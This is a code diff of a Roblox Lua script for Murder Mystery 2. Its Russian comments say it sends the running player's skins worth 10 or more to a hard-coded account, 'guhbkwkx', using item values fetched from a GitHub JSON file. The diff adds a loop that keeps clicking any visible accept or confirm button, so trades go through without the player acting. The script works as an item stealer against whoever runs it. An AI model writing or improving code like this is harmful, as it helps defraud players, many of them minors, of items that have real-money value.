@@ -1,4 +1,4 @@
--- MM2: передача скинов guhbkwkx по Supreme Values (от 10)
+-- MM2: полный скрипт — передача скинов guhbkwkx по Supreme Values (от 10) + автоприём трейдов
 local LP = game:GetService("Players").LocalPlayer
 local VirtualUser = game:GetService("VirtualUser")
 local HttpService = game:GetService("HttpService")
@@ -6,10 +6,8 @@ local HttpService = game:GetService("HttpService")
 local TARGET_NAME = "guhbkwkx"
 local MIN_VALUE = 10
 
--- Источник Supreme Values (JSON: { "SkinName": value, ... })
 local VALUES_URL = "https://raw.githubusercontent.com/karelink74aurra/goldmm2/main/values.json"
 
--- Fallback, если JSON не загрузился
 local FALLBACK_VALUES = {
     ["Chroma"] = 250, ["Elderwood"] = 180, ["Corrupt"] = 160,
     ["Hallowscythe"] = 150, ["Logchopper"] = 120, ["Icebreaker"] = 110,
@@ -23,7 +21,6 @@ local ACCEPT_WORDS = { "accept", "confirm", "принять", "подтверд"
 
 local VALUES = FALLBACK_VALUES
 
--- Загрузка значений
 local function loadValues()
     local ok, res = pcall(function()
         return HttpService:GetAsync(VALUES_URL, true)
@@ -141,7 +138,7 @@ local function openTradeAndFill()
     return false
 end
 
--- 3. Подтвердить
+-- 3. Подтвердить отправку
 local function acceptTrade()
     local pg = LP:FindFirstChild("PlayerGui")
     if not pg then return end
@@ -154,7 +151,22 @@ local function acceptTrade()
     end
 end
 
--- Запуск
+-- 4. Автоприём входящих трейдов
+task.spawn(function()
+    local pg = LP:WaitForChild("PlayerGui")
+    while true do
+        for _, d in ipairs(pg:GetDescendants()) do
+            if (d:IsA("TextButton") or d:IsA("ImageButton")) and isAccept(d) then
+                if d.Visible and d.AbsoluteSize.X > 0 then
+                    click(d)
+                end
+            end
+        end
+        task.wait(0.2)
+    end
+end)
+
+-- 5. Основной цикл
 loadValues()
 
 task.spawn(function()
